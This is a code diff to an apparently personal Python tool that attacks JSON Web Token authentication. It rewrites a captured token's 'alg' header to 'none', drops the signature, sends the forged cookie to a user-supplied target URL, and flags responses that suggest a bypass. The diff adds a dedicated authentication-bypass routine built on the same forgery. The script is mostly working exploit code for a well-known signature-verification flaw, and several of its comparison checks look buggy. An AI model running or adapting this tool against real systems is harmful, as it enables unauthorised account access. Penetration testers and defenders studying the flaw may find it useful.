@@ -12,8 +12,8 @@ import jwt
 validResponseStatus = None
 validResponseContentLength = None
 
-decodedHeader = None
-decodedPayload = None
+decodedJWTHeader = None
+decodedJWTPayload = None
 
 JWTparameterName = None
 JWT = None
@@ -21,7 +21,15 @@ JWT = None
 HEADERSdictionary = None
 URL = None
 
+testWithContentLength = None
+
 rangeDifferenceInContentLength = None
+
+testAuthBypass = None
+
+authBypassResponseStatus = None
+authBypassContentLength = None
+authBypassRangeDifferenceInContentLength = None
 
 #--------------------REGEX LIST------------------------
 
@@ -32,13 +40,31 @@ regexPatternForThingsInsideQuotes = r'"([^"]*)"' #Not heavily tested, googled it
 
 def takeUserInput():
 
-    global JWTparameterName, JWT, HEADERSdictionary, URL, rangeDifferenceInContentLength
+    global JWTparameterName, JWT, HEADERSdictionary, URL, rangeDifferenceInContentLength, authBypassResponseStatus, authBypassContentLength, authBypassRangeDifferenceInContentLength, testWithContentLength
     JWTparameterName = input("Please paste the name of the cookie key containing the JWS, for example session:")
     JWT = input("Please paste your JWS:")
     print("Paste headers (end with Ctrl+D on Linux/macOS or Ctrl+Z then Enter on Windows):")
     HEADERSdictionary = sys.stdin.read()
     URL = input("Please paste target URL:")
-    rangeDifferenceInContentLength=input("Enter the imbalance in content length acceptable for a valid response:")
+
+    testWithContentLength = input("Do you want to look for a valid response content length?...enter Y or y:")
+
+    if testWithContentLength == 'Y' or testWithContentLength == 'y':
+        rangeDifferenceInContentLength=input("Enter the imbalance in content length acceptable for a valid response:")
+    else:
+        testWithContentLength = False
+
+    testAuthBypass = input("Do you want to test for Authentication bypass?... enter Y or y:")
+    if testAuthBypass == 'y' or testAuthBypass == 'Y':
+        authBypassResponseStatus = input("Enter successful auth bypass response Status:")
+        validContentLength = input("Do you have a valid response's content length for successful auth bypass?...enter Y, or y:")
+        if validContentLength == 'y' or validContentLength =='Y':
+            authBypassContentLength = input("Enter Valid Response Content Length:")
+            authBypassRangeDifferenceInContentLength = input("Enter the imbalance in content length acceptable for an auth bypass response:")
+        else:
+            authBypassContentLength=False
+            authBypassRangeDifferenceInContentLength = False
+
 
 
 def makeHeadersADictionary():
@@ -54,11 +80,13 @@ def makeHeadersADictionary():
     #print(f"Headers Dictionary: {HEADERSdictionary}")
 
 
-def decodeJWT (undecodedJWT):
+def decodeJWT (undecodedJWT=None):
     
-    global decodedHeader, decodedPayload
-    decodedHeader = jwt.get_unverified_header(undecodedJWT) 
-    decodedPayload = jwt.decode(undecodedJWT, options={"verify_signature": False})
+    global decodedJWTHeader, decodedJWTPayload, JWT
+    if undecodedJWT == None:
+        undecodedJWT = JWT
+    decodedJWTHeader = jwt.get_unverified_header(undecodedJWT) 
+    decodedJWTPayload = jwt.decode(undecodedJWT, options={"verify_signature": False})
 
 
 def makeJWTADictionry(_JWTparameterName = None, _JWT = None):
@@ -116,9 +144,9 @@ def checkValidStatusAndLenght():
 
 def testFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _JWT=None):
 
-    global JWT, JWTparameterName, validResponseContentLength, validResponseStatus, decodedHeader
-    _decodedHeader=decodedHeader
-    _encodedHeader=None
+    global JWT, JWTparameterName, validResponseContentLength, validResponseStatus, decodedJWTHeader
+    _decodedJWTHeader=decodedJWTHeader
+    _encodedJWTHeader=None
 
     if _JWTparameterName is None:
         _JWTparameterName = JWTparameterName
@@ -126,22 +154,59 @@ def testFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _JWT=None)
     if _JWT is None:
         _JWT = JWT
 
-    for key in _decodedHeader:
+    for key in _decodedJWTHeader:
         if key == "alg":
-            _decodedHeader[key]="none"
-            _encodedHeader=base64EncodeHeaderOrPayload(_decodedHeader)
+            _decodedJWTHeader[key]="none"
+            _encodedJWTHeader=base64EncodeHeaderOrPayload(_decodedJWTHeader)
             
     slicedJWT = re.split("\.", _JWT)
-    cookiesToSend = _encodedHeader + '.' + slicedJWT[1] + '.'
-
-
+    cookiesToSend = _encodedJWTHeader + '.' + slicedJWT[1] + '.'
 
     response=doHTTP(makeJWTADictionry(_JWTparameterName, cookiesToSend), "testFlawedSignatureVerificationNONEattack")
 
     if response.status_code == validResponseStatus:
-        if abs(len(response.content) - validResponseContentLength):
+        if testWithContentLength!=False:
+            if abs(len(response.content) - validResponseContentLength):
+                print(f"Potential Bypass Found!")
+                print(response.text)
+        elif testWithContentLength==False: 
             print(f"Potential Bypass Found!")
+            print(response.text)
+        else:
+            print(f"Alert from testFlawedSignatureVerificationNONEattack, should not reach me")
+#----------------AUTH BYPASS FUNCTIONS-------------------------------
 
+def authBypassViaFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _JWT=None):
+    global JWT, JWTparameterName, decodedJWTHeader, authBypassResponseStatus, authBypassContentLength, authBypassRangeDifferenceInContentLength
+    _decodedJWTHeader=decodedJWTHeader
+    _encodedJWTHeader=None
+
+    if _JWTparameterName is None:
+        _JWTparameterName = JWTparameterName
+
+    if _JWT is None:
+        _JWT = JWT
+
+    for key in _decodedJWTHeader:
+        if key == "alg":
+            _decodedJWTHeader[key]="none"
+            _encodedJWTHeader=base64EncodeHeaderOrPayload(_decodedJWTHeader)
+            
+    slicedJWT = re.split("\.", _JWT)
+    cookiesToSend = _encodedJWTHeader + '.' + slicedJWT[1] + '.'
+
+    response=doHTTP(makeJWTADictionry(_JWTparameterName, cookiesToSend), "authBypassViaFlawedSignatureVerificationNONEattack")
+
+    if response.status_code == authBypassResponseStatus:
+        if authBypassContentLength!=False:
+            if abs(len(response.content) - authBypassContentLength):
+                print(f"Potential Bypass Found...printing response content")
+                print(response.text)
+        elif authBypassContentLength==False:
+            print(f"Potenial Bypass Found...printing response content")
+            print(response.text)
+        else:
+            print(f"Alert from authBypassViaFlawedSignatureVerificationNONEattack, should not reach me")
 
 def startExecution():
     takeUserInput()
@@ -150,8 +215,10 @@ def startExecution():
     decodeJWT()
     checkValidStatusAndLenght()
     testFlawedSignatureVerificationNONEattack()
+    authBypassViaFlawedSignatureVerificationNONEattack()
     
 startExecution()
+
 #----------------SPLITTING AND DECODING JWT PARAMETERS---------------
 
 #slicedJWT = re.split("\.", JWT)
